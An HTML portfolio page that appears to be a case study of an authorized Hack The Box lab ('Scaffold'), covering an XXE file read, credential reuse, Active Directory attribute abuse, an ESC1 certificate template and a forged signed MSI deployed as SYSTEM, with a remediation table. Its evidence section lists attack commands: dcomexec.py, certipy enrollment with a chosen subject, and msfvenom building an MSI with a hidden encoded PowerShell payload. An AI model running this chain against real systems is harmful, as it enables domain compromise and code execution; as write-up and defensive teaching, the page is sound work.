@@ -1,0 +1,102 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="Scaffold (Hack The Box, Medium Windows) case study: an unauthenticated XML settings write turned the deployment monitor into a file reader, a plaintext share password and two attribute-level permissions produced a developer, a weak code-signing key and an ESC1 template minted the identity the package pipeline trusted, and a forged installer was deployed as SYSTEM.">
+  <title>Scaffold: Case Study | ktito254</title>
+  <link rel="stylesheet" href="../assets/css/styles.css">
+  <script src="../assets/js/main.js" defer></script>
+</head>
+<body>
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="wrap nav">
+      <a class="brand" href="../index.html" aria-label="Portfolio home">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" aria-hidden="true"><path d="M12 2 4 6v6c0 5 3.4 8.4 8 10 4.6-1.6 8-5 8-10V6l-8-4Z"/><path d="m9 12 2 2 4-4"/></svg>
+        <span>ktito254<span class="accent">//</span>lab</span>
+      </a>
+      <button class="nav-toggle" type="button" aria-label="Open navigation" aria-controls="nav-links">Menu</button>
+      <ul class="nav-links" id="nav-links">
+        <li><a href="../index.html">Home</a></li>
+        <li><a href="../index.html#work">Case studies</a></li>
+        <li><a href="../index.html#approach">Approach</a></li>
+      </ul>
+    </div>
+  </header>
+  <main id="main">
+    <section class="hero">
+      <div class="wrap">
+        <p class="breadcrumb"><a href="../index.html">Home</a> / Case studies / Scaffold</p>
+        <p class="eyebrow">Hack The Box, authorized lab engagement</p>
+        <h1>Scaffold <span class="glow">/ Medium Windows</span></h1>
+        <p class="lede">The deployment monitor parses a stored XML settings row with a live resolver, so an unauthenticated write becomes a file read on a domain controller, and the file it reads is the deployment share's own credential store. Two permissions over a group attribute switch ACEs on and a quarantine deny right off, which produces a shell as a helpdesk user. A weakly protected code-signing key and a certificate template that accepts any subject mint the identity the package pipeline trusts, and a forged installer is deployed as SYSTEM.</p>
+        <div class="btn-row">
+          <a class="btn btn-primary" href="../docs/scaffold-writeup.md"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M6 3h9l4 4v14H6z"/><path d="M9 12h7M9 16h7"/></svg>Technical writeup</a>
+          <a class="btn btn-secondary" href="../docs/scaffold-poc.py"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="m8 8-4 4 4 4m8-8 4 4-4 4M14 4l-4 16"/></svg>Proof of concept</a>
+          <a class="btn btn-secondary" href="../docs/scaffold-assessment-report.md"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M4 5h16v14H4zM4 9h16M9 9v10"/></svg>Stakeholder report</a>
+        </div>
+      </div>
+    </section>
+    <section><div class="wrap">
+      <div class="section-head"><p class="eyebrow">01 / Result</p><h2>What was achieved</h2></div>
+      <div class="grid grid-3"><article class="card"><h3>Unauthenticated file read</h3><p>The monitoring endpoint accepts an XML settings document from any caller and stores it. Asking the monitor for settings makes the event service load that document with DTD processing enabled and a live resolver, so a settings row became an arbitrary read as the monitoring service account.</p><span class="tag good">foothold</span></article><article class="card"><h3>Attribute permissions to developer</h3><p>The share stores live credentials in plaintext beside a decoy one character away, and the working password is reused by a helpdesk user. A write right scoped to the <code>groupType</code> attribute then switched a self-membership ACE on and a quarantine deny right off, which is a shell over DCOM.</p><span class="tag good">privilege escalation</span></article><article class="card"><h3>SYSTEM through the pipeline</h3><p>Two code-signing bundles on the share cracked, and a certificate template that accepts an enrollee-supplied subject minted a packaging identity from a machine account. The signed installer that followed was uploaded, approved and installed by the deployment service as SYSTEM.</p><span class="tag good">user + root</span></article></div>
+    </div></section>
+    <section><div class="wrap">
+      <div class="section-head"><p class="eyebrow">02 / Attack chain</p><h2>How the box fell</h2><p>Every step was re-executed against the assigned lab host; public material was used only to identify the products and their fixed versions.</p></div>
+      <ol class="steps"><li class="step"><strong>Name the services</strong><span>A directory controller by its SMB and LDAP surface, a role-based package portal on IIS, and two non-standard ports answering with the same signature as the portal: the Deployment Toolkit monitor's event service and its OData endpoint. The host clock ran about seven hours behind, so every Kerberos request was wrapped in a time shim rather than debugged per request.</span></li><li class="step"><strong>Write a row, then make the server parse it</strong><span>The monitor's computer collection takes a free-form settings string with no authentication. Nothing happens until settings are requested, and that request is parsed with a resolver that can reach the network. Internal entities are refused on this host; an external DTD carrying a parameter entity is not, which turns the row into a file reader.</span></li><li class="step"><strong>Read the deployment share</strong><span>The reader runs as the monitoring account, which can read the share's control files. One names a deployment account that is genuinely expired, which looks like progress and is not. Another carries the live password next to a decoy one character away, and that password is reused by a helpdesk user and a service account.</span></li><li class="step"><strong>Enumerate what the graph does not draw</strong><span>Two groups carry unusual <code>groupType</code> values, so a membership review sees nothing. An identity management group holds a write right scoped to that single attribute, a helpdesk group holds GenericWrite over a quarantined account whose password sits in its own description field, and a deny-logon right is bound to a group SID.</span></li><li class="step"><strong>Five property writes and a shell</strong><span>Set the first group to security so its ACE is live, self-add to the group that can write the quarantined user, set the second group to distribution so its SID leaves every token and the deny right stops matching, clear the account's disabled bit, then self-add to the endpoint management group. WinRM still refused the account; MMC20 over DCOM did not.</span></li><li class="step"><strong>Mint the identity the pipeline trusts</strong><span>Two development signing bundles on the share opened to a wordlist and authenticated a developer over PKINIT. The second half came from a template published to every computer that allows the enrollee to choose the subject, which produced a certificate naming the packaging role the portal looks for as a substring.</span></li><li class="step"><strong>Forge the package and let the service install it</strong><span>The installer's identity was retargeted to a product the estate is already waiting to upgrade, the payload embedded as a single encoded token, the version moved above what was installed, and the file signed. Uploaded as the developer, approved as the validator, and the SYSTEM service claimed it and ran the embedded action.</span></li></ol>
+    </div></section>
+    <section><div class="wrap">
+      <div class="section-head"><p class="eyebrow">03 / Findings</p><h2>Weaknesses and fixes</h2></div>
+      <div class="table-wrap"><table><thead><tr><th>Finding</th><th>Severity</th><th>Remediation</th></tr></thead><tbody><tr><td>An unauthenticated endpoint stores XML and parses it with DTD processing and a live resolver</td><td class="sev critical">Critical</td><td>Turn off DTD processing, set the resolver to null on every configuration parse, and keep monitoring ports on a management network.</td></tr><tr><td>The deployment share stores live credentials in plaintext next to a decoy value</td><td class="sev critical">Critical</td><td>Move deployment credentials to a managed store, issue unique identities per service, and rotate them.</td></tr><tr><td>The deployment password is reused by a human helpdesk account and by a second service account</td><td class="sev high">High</td><td>Enforce unique credentials and monitor for reuse across account classes.</td></tr><tr><td>A write right scoped to the <code>groupType</code> attribute lets distribution groups become security groups, switching ACEs on</td><td class="sev critical">Critical</td><td>Remove the attribute level grant, alert on group attribute changes, and treat them as identity events.</td></tr><tr><td>Quarantine and logon restrictions are enforced through a group SID, so one attribute write removes the deny right</td><td class="sev high">High</td><td>Enforce quarantine on the account itself and never rely on a group SID that an attribute can switch off.</td></tr><tr><td>Exportable code-signing keys sit on a share behind weak passwords, and a template lets any machine choose its subject</td><td class="sev critical">Critical</td><td>Hold signing keys in hardware, remove exportable copies, drop enrollee-supplied subjects and require approval on signing templates.</td></tr><tr><td>The service installs a package that matches a name and a version and runs its actions as SYSTEM, with no hash pinning and no install telemetry</td><td class="sev critical">Critical</td><td>Pin the artefact by hash, verify a signed manifest, allow-list the signer per product, and log every install with the account that approved it.</td></tr></tbody></table></div>
+      <div class="callout"><p>The last finding is the one worth keeping. Everything the portal verified, signature, hash, identity and metadata, described a file the attacker built and signed. What stopped the chain was not a control but an accident of the comparison the service makes for its own convenience: a package that would not change the installed version was ignored, indefinitely, across two instances of the host. One version step above the installed product and the service fetched the payload within about two minutes. A pipeline whose only obstacle is an incidental comparison is not verifying anything that matters.</p></div>
+    </div></section>
+    <section><div class="wrap">
+      <div class="section-head">
+        <p class="eyebrow">04 / Evidence</p>
+        <h2>Key commands</h2>
+      </div>
+      <pre><code># the monitor takes a settings row from anyone, and parses it when asked for settings
+POST http://&lt;target&gt;:9801/Monitor/Computers   { "MacAddress": "&lt;fresh&gt;", "Settings": "&lt;xml with an external DTD&gt;" }
+GET  http://&lt;target&gt;:9800/Monitor/GetSettings?mac=&lt;fresh&gt;
+#  -&gt; the external DTD is fetched, and the file it names is returned to the attacker
+#     internal entity expansion is refused here; a parameter entity in an external DTD is not
+
+# the share's own configuration is the credential store, decoy and all
+Control/Bootstrap.ini      -&gt; a deployment account that is expired
+Control/CustomSettings.ini -&gt; the live password, one character from the decoy above it
+#  -&gt; that password authenticates a service account and a helpdesk user over SMB
+
+# the permissions that a membership review cannot see
+groupType on IT                     -&gt; 0x80000002   (security: the ACE below becomes live)
+self-add  r.wilson -&gt; Helpdesk operator              (GenericWrite over the quarantined user)
+groupType on Quarantined_Accounts   -&gt; 0x80000008   (distribution: the SID leaves the token)
+clear ACCOUNTDISABLE on m.carter, read its password from the description field
+self-add  m.carter -&gt; Endpoint Remote Management
+
+# a shell, by the transport the deny right did not cover
+dcomexec.py -object MMC20 &lt;domain&gt;/m.carter:'&lt;redacted&gt;'@&lt;target&gt; 'cmd /c whoami'
+#  -&gt;  scaffold\m.carter        (WinRM refused the same account)
+
+# the identity the pipeline trusts, from a template that accepts any subject
+certipy req -u 'DEVBOX$' -hashes &lt;redacted&gt; -ca &lt;ca&gt; -template PackagingCodeSigning -upn 'CN=Package_Developers'
+#  -&gt; a certificate whose subject satisfies a substring match on the portal's trust config
+
+# the artefact, and the one property that made the service act
+msfvenom -p windows/x64/exec CMD='powershell -nop -w hidden -ep bypass -EncodedCommand &lt;base64&gt;' -f msi -o pkg.msi
+msiinfo extract pkg.msi Binary.Payload | grep -a EncodedCommand      # a nested -c "..." would have been truncated
+msibuild pkg.msi -q "UPDATE Property SET Value='&lt;product code&gt;' WHERE Property='ProductCode'"
+msibuild pkg.msi -q "UPDATE Property SET Value='0.83.1.0'        WHERE Property='ProductVersion'"
+osslsigncode sign -pkcs12 signing.pfx -pass '&lt;redacted&gt;' -h sha256 -n "Package Developer" -in pkg.msi -out pkg_signed.msi
+
+# upload as the developer, approve as the validator, and wait for the service to claim it
+POST /Package/Upload                    (staged as Incoming, hash computed by the portal)
+POST /Validation/Approve/&lt;id&gt;           (signature, hash, identity and metadata all pass)
+#  -&gt;  the SYSTEM service fetches the payload it was built to run
+REQ &lt;target&gt; [-] "GET /payload.ps1 HTTP/1.1" 200 -
+HB1 nt authority\system @ DC</code></pre>
+    </div></section>
+  </main>
+  <footer class="site-footer"><div class="wrap"><span>Scaffold case study · ktito254</span><span>Authorized lab work only · © <span id="year">2026</span></span></div></footer>
+</body>
+</html>
